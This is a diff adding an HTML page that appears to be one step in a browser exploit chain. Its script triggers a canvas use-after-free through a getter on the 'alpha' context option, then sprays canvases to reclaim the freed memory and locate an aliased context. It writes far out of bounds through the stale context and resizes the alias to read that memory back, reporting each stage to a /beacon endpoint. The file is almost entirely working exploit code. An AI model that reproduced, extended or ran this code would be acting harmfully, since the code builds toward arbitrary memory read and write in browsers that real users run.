@@ -1,0 +1,109 @@
+<!--
+  p822v1 — the ALIAS-RESIZE far-read: resize the alias canvas AFTER the
+  far writes and check whether its declared rows expose the far region.
+
+  p819 S2 law: alias resize (48x1 -> 48x4) survived and backing stayed
+  shared. p822: resize BIG (48x1 -> 48x70000) after far writes — if the
+  backing grows in place (or re-allocates with data preserved), the far
+  rows become declared memory of the alias → far-read resolved.
+
+  If the resize zeroes the backing (re-alloc), the far region is
+  unreachable via alias — and the arbitrary-address path pivots.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>p822v1 - alias-resize far-read</title></head>
+<body><pre id="out">p822v1</pre>
+<script>
+'use strict';
+var O=document.getElementById('out');
+function say(s){O.textContent+='\n'+s;}
+var _imgs=[];for(var i=0;i<300;i++)_imgs.push(new Image());
+var _ix=0;
+function bk(tag,d){
+  var msg='P822-'+tag+': '+String(d).slice(0,900);
+  say(msg);
+  try{_imgs[_ix++%300].src='/beacon?m='+encodeURIComponent(msg)+'&t='+Date.now();}catch(e){}
+}
+bk('BOOT','p822v1 start');
+
+function triggerCanvasUAF(w,h){
+  var c=document.createElement('canvas');
+  c.width=w;c.height=h;
+  var stale=null;
+  var opts={};
+  Object.defineProperty(opts,'alpha',{get:function(){ stale=c.getContext('2d'); return true; }});
+  c.getContext('bitmaprenderer',opts);
+  return {staleCtx:stale, canvas:c};
+}
+
+function main(){
+  var uaf=triggerCanvasUAF(48,1);
+  var staleCtx=uaf.staleCtx;
+  if(!staleCtx){bk('FAIL','no-stale');return;}
+  var sprayCtxs=[];
+  for(var i=0;i<300;i++){
+    var sc=document.createElement('canvas');
+    sc.width=48;sc.height=1;
+    var sctx=sc.getContext('2d');
+    sctx.lineWidth=9999.99;
+    sprayCtxs.push({canvas:sc,ctx:sctx});
+  }
+  var lw1;try{lw1=staleCtx.lineWidth;}catch(e){lw1=-1;}
+  if(Math.abs(lw1-9999.99)>=0.01){bk('FAIL','no-reclaim lw='+lw1);return;}
+  for(var i2=0;i2<sprayCtxs.length;i2++) sprayCtxs[i2].ctx.lineWidth=1000+i2;
+  var lw2;try{lw2=staleCtx.lineWidth;}catch(e){lw2=-1;}
+  var aliasIdx=Math.round(lw2)-1000;
+  if(!(aliasIdx>=0&&aliasIdx<sprayCtxs.length)){bk('FAIL','no-alias lw2='+lw2);return;}
+  var alias=sprayCtxs[aliasIdx].ctx;
+  var aliasCanvas=sprayCtxs[aliasIdx].canvas;
+  bk('S1-OK','aliasIdx='+aliasIdx);
+
+  /* W: far writes via stale — row-unique markers */
+  var FAR = [4096, 16384, 65536];
+  var COLORS = ['rgb(16,32,64)','rgb(32,64,128)','rgb(64,128,255)'];
+  var EXP    = ['102040ff', '204080ff', '4080ffff'];
+  try{
+    var stamp=document.createElement('canvas'); stamp.width=4; stamp.height=1;
+    var sx=stamp.getContext('2d');
+    for (var fi=0; fi<FAR.length; fi++){
+      sx.fillStyle = COLORS[fi];
+      sx.fillRect(0,0,4,1);
+      var id = sx.getImageData(0,0,4,1);
+      try{ staleCtx.putImageData(id, 0, FAR[fi]); bk('W','y='+FAR[fi]+' ok'); }
+      catch(e){ bk('W-ERR','y='+FAR[fi]+': '+e.message); }
+    }
+  }catch(e){bk('W-ERR', e.message);}
+
+  /* R: alias RESIZE to 48x70000 AFTER the writes */
+  try{
+    aliasCanvas.height = 70000;
+    bk('R','alias resized to 48x70000');
+  }catch(e){bk('R-FAIL','resize threw: '+e.message); }
+
+  /* R2: far-row reads via the RESIZED alias */
+  try{
+    for (var ri=0; ri<FAR.length; ri++){
+      var yFar = FAR[ri];
+      var got='';
+      try{
+        var idr = alias.getImageData(0, yFar, 1, 1);
+        got = (function(id){var s='';for(var j=0;j<4;j++)s+=('0'+id.data[j].toString(16)).slice(-2);return s;})(idr);
+      }catch(e){ got='ERR:'+e.message; }
+      bk('R2','alias-row '+yFar+' = '+got+' (expected '+EXP[ri]+')');
+    }
+  }catch(e){bk('R2-ERR', e.message);}
+
+  /* R3: control — the near rows still shared? */
+  try{
+    var idn = alias.getImageData(0,0,1,1);
+    var s0='';for(var j=0;j<4;j++)s0+=('0'+idn.data[j].toString(16)).slice(-2);
+    bk('R3','alias-row0 after resize = '+s0);
+  }catch(e){bk('R3-ERR', e.message);}
+
+  bk('DONE','p822 v1 complete');
+}
+setTimeout(main, 200);
+</script>
+</body>
+</html>
